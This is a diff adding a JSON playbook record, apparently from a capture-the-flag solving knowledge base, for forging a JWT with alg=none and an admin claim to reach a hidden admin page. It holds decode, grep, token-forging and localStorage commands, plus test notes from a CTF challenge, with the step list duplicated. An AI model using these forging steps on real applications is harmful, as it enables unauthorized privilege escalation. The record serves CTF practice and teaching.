@@ -1,0 +1,406 @@
+{
+  "schema_version": "1.0",
+  "record_scope": "technique",
+  "search_visibility": "technique",
+  "aliases": [],
+  "related_techniques": [],
+  "required_evidence": [],
+  "prerequisite_checks": [],
+  "tool_details": [],
+  "expected_results": {
+    "success_criteria": [],
+    "artifacts": [],
+    "confidence": ""
+  },
+  "failure_modes": [],
+  "difficulty_rationale": "",
+  "estimated_time": {
+    "min_minutes": 0,
+    "max_minutes": 0,
+    "notes": ""
+  },
+  "secrets_policy": {
+    "scope": "technique",
+    "contains_live_secrets": false,
+    "redaction": "flags,credentials,tokens,private_keys",
+    "challenge_context_ref": ""
+  },
+  "challenge_context": {},
+  "quality_flags": [
+    "possible_secret",
+    "missing_required_evidence",
+    "missing_estimated_time"
+  ],
+  "id": "web-jwt-none",
+  "technique_id": "TECH-9A0377ACD2D2AC10",
+  "name": "JWT alg=none to admin access",
+  "category": "web",
+  "schema_category": "",
+  "subcategory": "jwt",
+  "platform": "generic",
+  "difficulty": "easy",
+  "os": "",
+  "services": [],
+  "technologies": [
+    "JavaScript",
+    "JWT",
+    "localStorage"
+  ],
+  "description": "Test whether a JWT-protected application accepts an unsigned token, a tampered claim, or a weak HMAC secret. In frontend-only apps the token may be decoded in JavaScript and stored in localStorage, so changing the admin claim and reloading is enough even when the signature is ignored.",
+  "concept": "Decode the JWT, inspect where it is validated, then try alg=none/empty signature and privileged claim changes (admin/role) in the token store.",
+  "objective": "Escalate a guest JWT to admin access and recover the privileged page/flag.",
+  "prerequisites": [],
+  "indicators": [
+    "JWT in localStorage or a cookie",
+    "guest token with alg=none or an ignored signature",
+    "frontend calls atob(token.split('.')[1]) and branches on payload.admin/role",
+    "admin panel hidden only by client-side JS"
+  ],
+  "flag_method": {
+    "method": "Tamper the JWT claims (admin/role) and/or use alg=none with an ignored/empty signature; read the privileged page or API.",
+    "format": "PREFIX{...}"
+  },
+  "lessons_learned": [
+    "A JWT with alg=none or an ignored signature is not authenticated data.",
+    "Client-side JWT decoding is not authorization: changing the payload in localStorage and reloading can unlock frontend-only admin panels.",
+    "Always inspect localStorage/sessionStorage, not only cookies, for session tokens.",
+    "Even if the admin panel is hidden by CSS/JS, the privileged data may already be in the client bundle or rendered after the claim check."
+  ],
+  "negative_results": [],
+  "source": {},
+  "source_urls": [],
+  "source_repository": "",
+  "author": "",
+  "license": "",
+  "verification": {
+    "status": "tested",
+    "tested": true,
+    "notes": "Executed on The Token That Lies (Hostinger static page). Guest JWT had header {alg:none} and payload {user:guest,admin:false}. Forging {user:guest,admin:true}, storing it in localStorage session_token, and reloading made the admin panel visible and rendered the challenge flag. The flag value is redacted here.",
+    "evidence": "Browser: initial status GUEST; after forged token, status ADMINISTRATOR, #admin-panel visible, #flag-output returned the exact HackCTF flag. The same flag was present in the page's secret character array.",
+    "method": "",
+    "independent": false,
+    "reproduced_at": "",
+    "evidence_level": "",
+    "reviewer": "",
+    "updated_at": "2026-11-29T08:29:06.207980+00:00"
+  },
+  "validation_status": "partially_verified",
+  "validation_notes": "Executed on The Token That Lies (Hostinger static page). Guest JWT had header {alg:none} and payload {user:guest,admin:false}. Forging {user:guest,admin:true}, storing it in localStorage session_token, and reloading made the admin panel visible and rendered the challenge flag. The flag value is redacted here. Browser: initial status GUEST; after forged token, status ADMINISTRATOR, #admin-panel visible, #flag-output returned the exact HackCTF flag. The same flag was present in the page's secret character array.",
+  "when": {
+    "signals": [
+      "jwt",
+      "login",
+      "cookie",
+      "authorization",
+      "role",
+      "admin",
+      "session_token in localStorage",
+      "frontend decodes the JWT payload"
+    ],
+    "services": [
+      "http",
+      "https"
+    ],
+    "not_for": [],
+    "os": ""
+  },
+  "steps": [
+    {
+      "id": "decode",
+      "order": 1,
+      "phase": "enumerate",
+      "title": "Decode the JWT",
+      "action": "Decode the JWT header and payload without verifying the signature. Note the algorithm and the role/admin claims.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [
+        ""
+      ],
+      "command": "python3 -c \"import base64,json,sys; t=sys.argv[1].split('.'); print(json.loads(base64.urlsafe_b64decode(t[0]+'=='*((4-len(t[0])%4)%4)))); print(json.loads(base64.urlsafe_b64decode(t[1]+'=='*((4-len(t[1])%4)%4))))\" '{token}'",
+      "commands": [
+        {
+          "shell": "python3 -c \"import base64,json,sys; t=sys.argv[1].split('.'); print(json.loads(base64.urlsafe_b64decode(t[0]+'=='*((4-len(t[0])%4)%4)))); print(json.loads(base64.urlsafe_b64decode(t[1]+'=='*((4-len(t[1])%4)%4))))\" '{token}'",
+          "description": "",
+          "expected": "Header contains alg; payload contains user/role/admin claims."
+        }
+      ],
+      "code": "",
+      "language": "python",
+      "tool": "",
+      "expected": "Header contains alg; payload contains user/role/admin claims.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Decode manually with base64url; check cookies and localStorage for the token.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "where",
+      "order": 2,
+      "phase": "enumerate",
+      "title": "Find where the token is validated",
+      "action": "Check whether the server verifies the token or the frontend merely decodes the payload. Look for localStorage/sessionStorage session_token, atob(token.split('.')[1]), JSON.parse, and payload.admin/role branches.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [
+        ""
+      ],
+      "command": "grep -nE \"localStorage|sessionStorage|atob|split\\\\('.'\\\\)|admin|role\" page.html",
+      "commands": [
+        {
+          "shell": "grep -nE \"localStorage|sessionStorage|atob|split\\\\('.'\\\\)|admin|role\" page.html",
+          "description": "",
+          "expected": "Client-side validation path or an API request that carries the token."
+        }
+      ],
+      "code": "",
+      "language": "javascript",
+      "tool": "",
+      "expected": "Client-side validation path or an API request that carries the token.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Use browser DevTools Application/Storage and Network tabs.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "none",
+      "order": 3,
+      "phase": "exploit",
+      "title": "Try alg=none / empty signature",
+      "action": "Set the header alg to none, keep the payload, and remove or dummy the signature. Replay the token in the same storage/cookie location.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [
+        ""
+      ],
+      "command": "",
+      "commands": [],
+      "code": "header = {'alg':'none'}\npayload = {'user':'guest','admin':True}\ntoken = b64url(json(header)) + '.' + b64url(json(payload)) + '.'",
+      "language": "python",
+      "tool": "",
+      "expected": "Server or frontend accepts the token and shows the authenticated/admin page.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Try a weak HMAC secret with a small wordlist.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "medium"
+    },
+    {
+      "id": "claims",
+      "order": 4,
+      "phase": "exploit",
+      "title": "Change role/admin claims",
+      "action": "Set role=admin, is_admin=true, or admin=true in the payload. If the frontend stores the token in localStorage, write the forged token with localStorage.setItem and reload.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [
+        ""
+      ],
+      "command": "",
+      "commands": [],
+      "code": "localStorage.setItem('session_token', forgedToken); location.reload();",
+      "language": "javascript",
+      "tool": "",
+      "expected": "Admin panel or privileged API response appears.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Also try the forged token as a cookie/Authorization: Bearer header.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "medium"
+    },
+    {
+      "id": "read",
+      "order": 5,
+      "phase": "verify",
+      "title": "Read the privileged page/flag",
+      "action": "Inspect the admin panel or privileged API response for the flag. Confirm the token payload used and the exact request/storage location.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [
+        ""
+      ],
+      "command": "",
+      "commands": [],
+      "code": "document.getElementById('flag-output')?.innerText",
+      "language": "javascript",
+      "tool": "",
+      "expected": "Exact flag string in HackCTF{...} or the platform's format.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "decode",
+      "order": 1,
+      "phase": "enumerate",
+      "title": "Decode the JWT",
+      "action": "Decode the JWT header and payload without verifying the signature. Note the algorithm and the role/admin claims.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [
+        ""
+      ],
+      "command": "python3 -c \"import base64,json,sys; t=sys.argv[1].split('.'); print(json.loads(base64.urlsafe_b64decode(t[0]+'=='*((4-len(t[0])%4)%4)))); print(json.loads(base64.urlsafe_b64decode(t[1]+'=='*((4-len(t[1])%4)%4))))\" '{token}'",
+      "commands": [
+        {
+          "shell": "python3 -c \"import base64,json,sys; t=sys.argv[1].split('.'); print(json.loads(base64.urlsafe_b64decode(t[0]+'=='*((4-len(t[0])%4)%4)))); print(json.loads(base64.urlsafe_b64decode(t[1]+'=='*((4-len(t[1])%4)%4))))\" '{token}'",
+          "description": "",
+          "expected": "Header contains alg; payload contains user/role/admin claims."
+        }
+      ],
+      "code": "",
+      "language": "python",
+      "tool": "",
+      "expected": "Header contains alg; payload contains user/role/admin claims.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Decode manually with base64url; check cookies and localStorage for the token.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "where",
+      "order": 2,
+      "phase": "enumerate",
+      "title": "Find where the token is validated",
+      "action": "Check whether the server verifies the token or the frontend merely decodes the payload. Look for localStorage/sessionStorage session_token, atob(token.split('.')[1]), JSON.parse, and payload.admin/role branches.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [
+        ""
+      ],
+      "command": "grep -nE \"localStorage|sessionStorage|atob|split\\\\('.'\\\\)|admin|role\" page.html",
+      "commands": [
+        {
+          "shell": "grep -nE \"localStorage|sessionStorage|atob|split\\\\('.'\\\\)|admin|role\" page.html",
+          "description": "",
+          "expected": "Client-side validation path or an API request that carries the token."
+        }
+      ],
+      "code": "",
+      "language": "javascript",
+      "tool": "",
+      "expected": "Client-side validation path or an API request that carries the token.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Use browser DevTools Application/Storage and Network tabs.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "none",
+      "order": 3,
+      "phase": "exploit",
+      "title": "Try alg=none / empty signature",
+      "action": "Set the header alg to none, keep the payload, and remove or dummy the signature. Replay the token in the same storage/cookie location.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [
+        ""
+      ],
+      "command": "",
+      "commands": [],
+      "code": "header = {'alg':'none'}\npayload = {'user':'guest','admin':True}\ntoken = b64url(json(header)) + '.' + b64url(json(payload)) + '.'",
+      "language": "python",
+      "tool": "",
+      "expected": "Server or frontend accepts the token and shows the authenticated/admin page.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Try a weak HMAC secret with a small wordlist.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "medium"
+    },
+    {
+      "id": "claims",
+      "order": 4,
+      "phase": "exploit",
+      "title": "Change role/admin claims",
+      "action": "Set role=admin, is_admin=true, or admin=true in the payload. If the frontend stores the token in localStorage, write the forged token with localStorage.setItem and reload.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [
+        ""
+      ],
+      "command": "",
+      "commands": [],
+      "code": "localStorage.setItem('session_token', forgedToken); location.reload();",
+      "language": "javascript",
+      "tool": "",
+      "expected": "Admin panel or privileged API response appears.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Also try the forged token as a cookie/Authorization: Bearer header.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "medium"
+    },
+    {
+      "id": "read",
+      "order": 5,
+      "phase": "verify",
+      "title": "Read the privileged page/flag",
+      "action": "Inspect the admin panel or privileged API response for the flag. Confirm the token payload used and the exact request/storage location.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [
+        ""
+      ],
+      "command": "",
+      "commands": [],
+      "code": "document.getElementById('flag-output')?.innerText",
+      "language": "javascript",
+      "tool": "",
+      "expected": "Exact flag string in HackCTF{...} or the platform's format.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "browser_automation",
+    "curl",
+    "python",
+    "run_solver"
+  ],
+  "playbook_type": "technique",
+  "success_count": 1,
+  "failure_count": 0,
+  "pending_review": [
+    {
+      "kind": "secret_redaction",
+      "fields": [
+        "steps[3].code"
+      ],
+      "action": "review_and_move_to_challenge_context",
+      "at": "2026-11-29T08:29:06.209571+00:00"
+    }
+  ],
+  "created_at": "2026-11-21T15:08:25.718887+00:00",
+  "updated_at": "2026-11-29T08:29:06.287111+00:00"
+}
